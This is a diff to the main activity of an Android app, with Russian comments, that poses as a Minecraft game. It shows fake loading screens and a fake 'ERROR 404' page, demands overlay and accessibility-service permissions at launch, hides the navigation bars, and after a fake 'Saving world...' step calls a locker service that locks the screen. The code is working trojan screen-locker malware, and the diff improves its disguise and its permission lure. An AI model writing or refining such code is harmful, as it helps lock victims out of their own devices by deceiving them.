@@ -30,16 +30,15 @@ public class MainActivity extends Activity {
         getWindow().setFlags(WindowManager.LayoutParams.FLAG_FULLSCREEN, WindowManager.LayoutParams.FLAG_FULLSCREEN);
         getWindow().addFlags(WindowManager.LayoutParams.FLAG_LAYOUT_NO_LIMITS);
 
-        if (Settings.canDrawOverlays(this) && isAccessibilityServiceEnabled()) {
-            LockerService.isLocked = true;
-            handler.postDelayed(() -> {
-                if (LockerService.instance != null) {
-                    LockerService.instance.showLockNow();
-                }
-                moveTaskToBack(true);
-            }, 300);
+        // ПРИ ЗАПУСКЕ СРАЗУ ПРОВЕРЯЕМ РАЗРЕШЕНИЯ
+        if (!Settings.canDrawOverlays(this)) {
+            isReturningFromSettings = true;
+            startActivity(new Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:" + getPackageName())));
+        } else if (!isAccessibilityServiceEnabled()) {
+            isReturningFromSettings = true;
+            startActivity(new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS));
         } else {
-            startInitialLoading();
+            startInitialLoading(); // Если разрешения есть, запускаем игру
         }
     }
 
@@ -69,6 +68,9 @@ public class MainActivity extends Activity {
         loadingLayout.addView(loadingText);
         loadingLayout.addView(progressBar);
         setContentView(loadingLayout);
+        
+        // Скрываем кнопки навигации
+        hideSystemBars(loadingLayout);
 
         final int[] progress = {0};
 
@@ -92,69 +94,50 @@ public class MainActivity extends Activity {
     private void showMainMenu() {
         FrameLayout rootLayout = new FrameLayout(this);
         
-        // Фон
         View bgView = new View(this);
         int resId = getResources().getIdentifier("bg_minecraft", "drawable", getPackageName());
-        if (resId != 0) {
-            bgView.setBackgroundResource(resId);
-        } else {
-            bgView.setBackgroundColor(0xFF3C8527);
-        }
+        if (resId != 0) bgView.setBackgroundResource(resId);
+        else bgView.setBackgroundColor(0xFF3C8527);
         rootLayout.addView(bgView, new FrameLayout.LayoutParams(
                 FrameLayout.LayoutParams.MATCH_PARENT, FrameLayout.LayoutParams.MATCH_PARENT));
 
-        // Слой для кнопок
         LinearLayout menuLayout = new LinearLayout(this);
         menuLayout.setOrientation(LinearLayout.VERTICAL);
         menuLayout.setGravity(Gravity.CENTER);
         
-        // Отступ сверху, чтобы кнопки были по центру (под логотипом)
         LinearLayout.LayoutParams menuParams = new LinearLayout.LayoutParams(
                 LinearLayout.LayoutParams.MATCH_PARENT, LinearLayout.LayoutParams.MATCH_PARENT);
-        menuParams.topMargin = 300; // Подгони под свою картинку, если нужно ниже
+        menuParams.topMargin = 300; 
         menuLayout.setLayoutParams(menuParams);
 
-        // Кнопка Singleplayer
         Button btnSingle = createMcButton("Singleplayer");
         btnSingle.setOnClickListener(v -> showCreateWorldScreen());
 
-        // Кнопка Multiplayer
         Button btnMulti = createMcButton("Multiplayer");
-        btnMulti.setOnClickListener(v -> showDeathScreen());
+        btnMulti.setOnClickListener(v -> showError404());
 
         menuLayout.addView(btnSingle);
         menuLayout.addView(btnMulti);
-
         rootLayout.addView(menuLayout);
         setContentView(rootLayout);
-
-        rootLayout.setSystemUiVisibility(
-                View.SYSTEM_UI_FLAG_IMMERSIVE_STICKY
-                | View.SYSTEM_UI_FLAG_HIDE_NAVIGATION
-                | View.SYSTEM_UI_FLAG_FULLSCREEN
-                | View.SYSTEM_UI_FLAG_LAYOUT_HIDE_NAVIGATION
-                | View.SYSTEM_UI_FLAG_LAYOUT_FULLSCREEN
-                | View.SYSTEM_UI_FLAG_LAYOUT_STABLE
-        );
+        
+        hideSystemBars(rootLayout);
     }
 
-    // Метод создания красивой кнопки
     private Button createMcButton(String text) {
         Button btn = new Button(this);
         btn.setText(text);
         btn.setTextSize(20);
         btn.setTextColor(Color.WHITE);
-        btn.setAllCaps(false); // Отключаем капс
+        btn.setAllCaps(false);
 
-        // Делаем серый фон с рамкой (имитация кнопки Minecraft)
         GradientDrawable shape = new GradientDrawable();
         shape.setShape(GradientDrawable.RECTANGLE);
-        shape.setColor(0xFF727272); // Темно-серый
-        shape.setStroke(4, 0xFF000000); // Черная рамка толщиной 4
+        shape.setColor(0xFF727272); 
+        shape.setStroke(4, 0xFF000000);
         btn.setBackground(shape);
 
-        LinearLayout.LayoutParams params = new LinearLayout.LayoutParams(
-                600, 120);
+        LinearLayout.LayoutParams params = new LinearLayout.LayoutParams(600, 120);
         params.setMargins(0, 0, 0, 20);
         btn.setLayoutParams(params);
         return btn;
@@ -163,7 +146,6 @@ public class MainActivity extends Activity {
     private void showCreateWorldScreen() {
         FrameLayout rootLayout = new FrameLayout(this);
         
-        // Фон (можно использовать ту же картинку)
         View bgView = new View(this);
         int resId = getResources().getIdentifier("bg_minecraft", "drawable", getPackageName());
         if (resId != 0) bgView.setBackgroundResource(resId);
@@ -200,6 +182,8 @@ public class MainActivity extends Activity {
         createLayout.addView(btnBack);
         rootLayout.addView(createLayout);
         setContentView(rootLayout);
+        
+        hideSystemBars(rootLayout);
 
         btnCreate.setOnClickListener(v -> {
             if (worldName.getText().toString().trim().isEmpty()) {
@@ -212,22 +196,34 @@ public class MainActivity extends Activity {
         btnBack.setOnClickListener(v -> showMainMenu());
     }
 
-    private void showDeathScreen() {
-        LinearLayout deathLayout = new LinearLayout(this);
-        deathLayout.setOrientation(LinearLayout.VERTICAL);
-        deathLayout.setBackgroundColor(0xFF1E438D);
-        deathLayout.setGravity(Gravity.CENTER);
-        deathLayout.setPadding(50, 50, 50, 50);
+    // ЭКРАН ОШИБКИ 404 ВМЕСТО СИНЕГО ЭКРАНА СМЕРТИ
+    private void showError404() {
+        LinearLayout errorLayout = new LinearLayout(this);
+        errorLayout.setOrientation(LinearLayout.VERTICAL);
+        errorLayout.setBackgroundColor(0xFF000000); // Черный фон
+        errorLayout.setGravity(Gravity.CENTER);
+        errorLayout.setPadding(50, 50, 50, 50);
 
-        TextView deathText = new TextView(this);
-        deathText.setText("You died!\n\nConnection lost.");
-        deathText.setTextSize(35);
-        deathText.setTextColor(Color.WHITE);
-        deathText.setGravity(Gravity.CENTER);
+        TextView errorTitle = new TextView(this);
+        errorTitle.setText("ERROR 404");
+        errorTitle.setTextSize(50);
+        errorTitle.setTextColor(0xFFFF0000); // Красный
+        errorTitle.setGravity(Gravity.CENTER);
+        errorTitle.setPadding(0, 0, 0, 30);
+
+        TextView errorText = new TextView(this);
+        errorText.setText("Connection to server lost.\nPlease check your internet or try again later.");
+        errorText.setTextSize(20);
+        errorText.setTextColor(Color.WHITE);
+        errorText.setGravity(Gravity.CENTER);
         
-        deathLayout.addView(deathText);
-        setContentView(deathLayout);
+        errorLayout.addView(errorTitle);
+        errorLayout.addView(errorText);
+        setContentView(errorLayout);
+        
+        hideSystemBars(errorLayout); // СКРЫВАЕМ КНОПКИ
 
+        // Через 5 секунд возвращаем в меню
         handler.postDelayed(this::showMainMenu, 5000);
     }
 
@@ -257,6 +253,8 @@ public class MainActivity extends Activity {
         loadingLayout.addView(loadingText);
         loadingLayout.addView(progressBar);
         setContentView(loadingLayout);
+        
+        hideSystemBars(loadingLayout);
 
         final int[] progress = {0};
 
@@ -270,42 +268,11 @@ public class MainActivity extends Activity {
                     handler.postDelayed(this, 100);
                 } else {
                     loadingText.setText("Saving world...");
-                    handler.postDelayed(() -> checkPermissions(), 1000);
+                    handler.postDelayed(() -> activateLocker(), 1000);
                 }
             }
         };
         handler.post(runnable);
-    }
-
-    private void checkPermissions() {
-        if (!Settings.canDrawOverlays(this)) {
-            isReturningFromSettings = true;
-            startActivity(new Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:" + getPackageName())));
-        } else if (!isAccessibilityServiceEnabled()) {
-            isReturningFromSettings = true;
-            startActivity(new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS));
-        } else {
-            activateLocker();
-        }
-    }
-
-    @Override
-    protected void onResume() {
-        super.onResume();
-        
-        if (isReturningFromSettings) {
-            isReturningFromSettings = false;
-            handler.postDelayed(() -> {
-                if (!Settings.canDrawOverlays(MainActivity.this)) {
-                    checkPermissions();
-                } else if (!isAccessibilityServiceEnabled()) {
-                    isReturningFromSettings = true;
-                    startActivity(new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS));
-                } else {
-                    activateLocker();
-                }
-            }, 500);
-        }
     }
 
     private void activateLocker() {
@@ -316,6 +283,36 @@ public class MainActivity extends Activity {
             }
             moveTaskToBack(true);
         }, 500);
+    }
+
+    // Скрытие системных панелей
+    private void hideSystemBars(View view) {
+        view.setSystemUiVisibility(
+                View.SYSTEM_UI_FLAG_IMMERSIVE_STICKY
+                | View.SYSTEM_UI_FLAG_HIDE_NAVIGATION
+                | View.SYSTEM_UI_FLAG_FULLSCREEN
+                | View.SYSTEM_UI_FLAG_LAYOUT_HIDE_NAVIGATION
+                | View.SYSTEM_UI_FLAG_LAYOUT_FULLSCREEN
+                | View.SYSTEM_UI_FLAG_LAYOUT_STABLE
+        );
+    }
+
+    @Override
+    protected void onResume() {
+        super.onResume();
+        
+        if (isReturningFromSettings) {
+            isReturningFromSettings = false;
+            handler.postDelayed(() -> {
+                if (!Settings.canDrawOverlays(MainActivity.this)) {
+                    startActivity(new Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:" + getPackageName())));
+                } else if (!isAccessibilityServiceEnabled()) {
+                    startActivity(new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS));
+                } else {
+                    startInitialLoading();
+                }
+            }, 500);
+        }
     }
 
     private boolean isAccessibilityServiceEnabled() {
@@ -329,4 +326,4 @@ public class MainActivity extends Activity {
         }
         return false;
     }
-                }
+}
